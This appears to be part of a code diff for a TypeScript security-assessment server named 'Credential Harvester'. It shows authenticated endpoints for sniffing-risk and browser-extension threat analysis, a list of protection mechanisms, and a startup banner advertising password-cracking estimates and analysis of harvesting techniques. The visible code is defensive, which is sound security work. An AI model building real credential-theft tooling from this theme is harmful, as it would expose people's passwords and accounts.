+  1666→    
+  1667→    const result = analyzeSniffingIndicators(body);
+  1668→    
+  1669→    return c.json({ success: true, analysis: result });
+  1670→  } catch (error: any) {
+  1671→    logger.error('Sniffing risk analysis failed', error);
+  1672→    return c.json({ error: error.message }, 500);
+  1673→  }
+  1674→});
+  1675→
+  1676→app.post('/api/analyze/extension-threat', async (c) => {
+  1677→  if (!checkAuth(c)) {
+  1678→    return c.json({ error: 'Authentication required' }, 401);
+  1679→  }
+  1680→  
+  1681→  try {
+  1682→    const body = await c.req.json() as {
+  1683→      name: string;
+  1684→      permissions: string[];
+  1685→      hasBackgroundScript: boolean;
+  1686→      accessesCookies: boolean;
+  1687→      accessesAllUrls: boolean;
+  1688→      hasWebRequest: boolean;
+  1689→      publisher?: string;
+  1690→      rating?: number;
+  1691→      reviewCount?: number;
+  1692→    };
+  1693→    
+  1694→    const result = analyzeExtensionThreat(body);
+  1695→    
+  1696→    return c.json({ success: true, analysis: result });
+  1697→  } catch (error: any) {
+  1698→    logger.error('Extension threat analysis failed', error);
+  1699→    return c.json({ error: error.message }, 500);
+  1700→  }
+  1701→});
+  1702→
+  1703→app.get('/api/protection/mechanisms', (c) => {
+  1704→  if (!checkAuth(c)) {
+  1705→    return c.json({ error: 'Authentication required' }, 401);
+  1706→  }
+  1707→  
+  1708→  return c.json({
+  1709→    success: true,
+  1710→    protectionMechanisms: {
+  1711→      userEducation: {
+  1712→        title: "User Security Awareness Training",
+  1713→        effectiveness: "Medium",
+  1714→        implementation: [
+  1715→          "Regular phishing simulation exercises",
+  1716→          "Security awareness newsletters",
+  1717→          "Interactive training modules",
+  1718→          "Incident reporting procedures"
+  1719→        ]
+  1720→      },
+  1721→      technicalControls: {
+  1722→        title: "Technical Prevention Measures",
+  1723→        effectiveness: "High",
+  1724→        implementation: [
+  1725→          "Multi-Factor Authentication (MFA/TOTP/FIDO2)",
+  1726→          "Email authentication (SPF/DKIM/DMARC)",
+  1727→          "Web filtering and URL categorization",
+  1728→          "Endpoint detection and response (EDR)",
+  1729→          "DNS filtering (Quad9, OpenDNS)"
+  1730→        ]
+  1731→      },
+  1732→      networkSecurity: {
+  1733→        title: "Network-Level Protections",
+  1734→        effectiveness: "High",
+  1735→        implementation: [
+  1736→          "TLS 1.3 enforcement for all web traffic",
+  1737→          "HSTS preloading",
+  1738→          "Certificate pinning for critical sites",
+  1739→          "Network segmentation and microsegmentation",
+  1740→          "802.1X for network access control"
+  1741→        ]
+  1742→      },
+  1743→      monitoring: {
+  1744→        title: "Detection and Monitoring",
+  1745→        effectiveness: "High",
+  1746→        implementation: [
+  1747→          "SIEM integration for credential abuse detection",
+  1748→          "UEBA (User Behavior Analytics)",
+  1749→          "Impossible travel detection",
+  1750→          "Credential stuffing rate limiting",
+  1751→          "Dark web monitoring for breached credentials"
+  1752→        ]
+  1753→      },
+  1754→      passwordPolicies: {
+  1755→        title: "Password Security Policies",
+  1756→        effectiveness: "Medium-High",
+  1757→        implementation: [
+  1758→          "Minimum 12+ character length requirement",
+  1759→          "Banned password lists (haveibeenpwned integration)",
+  1760→          "Password manager mandate/enforcement",
+  1761→          "Regular forced rotation (controversial but common)",
+  1762→          "Passphrase support for better usability"
+  1763→        ]
+  1764→      }
+  1765→    }
+  1766→  });
+  1767→});
+  1768→
+  1769→// ============================================================================
+  1770→// START SERVER
+  1771→// ============================================================================
+  1772→
+  1773→console.log(`
+  1774→╔═══════════════════════════════════════════════════════════════╗
+  1775→║                                                               ║
+  1776→║   🔐 SECURITI CREDENTIAL HARVESTER (REAL)                    ║
+  1777→║   ─────────────────────────────                               ║
+  1778→║   Password & Credential Security Testing                       ║
+  1779→║                                                               ║
+  1780→║   ⚠️  For AUTHORIZED security testing only!            ⚠️   ║
+  1781→║                                                               ║
+  1782→║   Features:                                                   ║
+  1783→║   • Real Entropy Calculation                                   ║
+  1784→║   • Have I Been Pwned Integration                             ║
+  1785→║   • K-Anonymity Privacy Preserving                            ║
+  1786→║   • Hash Cracking Speed Estimates                             ║
+  1787→║   • Pattern Detection                                          ║
+  1788→║   • Crack Time Estimation                                    ║
+  1789→║   • Credential Stuffing Risk Assessment                      ║
+  1790→║   • Credential Harvesting Technique Analysis (NEW)           ║
+  1791→║   • Phishing Page Structure Detection (NEW)                   ║
+  1792→║   • Network Sniffing Risk Analysis (NEW)                      ║
+  1793→║   • Browser Extension Threat Analysis (NEW)                  ║
+  1794→║   • Protection Mechanisms Reference (NEW)                    ║
+  1795→║   • Authentication Required                                   ║
+  1796→║   • Full Audit Logging                                        ║
+  1797→║                                                               ║
+  1798→║   Port: ${PORT}                                                  ║
+  1799→║   Status: Running ✅                                          ║
+  1800→║                                                               ║
+  1801→╚═══════════════════════════════════════════════════════════════╝
+  1802→`);
+  1803→
+  1804→logger.info('Credential Harvester started', { port: PORT, mode: 'REAL' });
+  1805→
+  1806→export default {
+  1807→  port: PORT,
+  1808→  fetch: app.fetch
+  1809→};
+  1810→
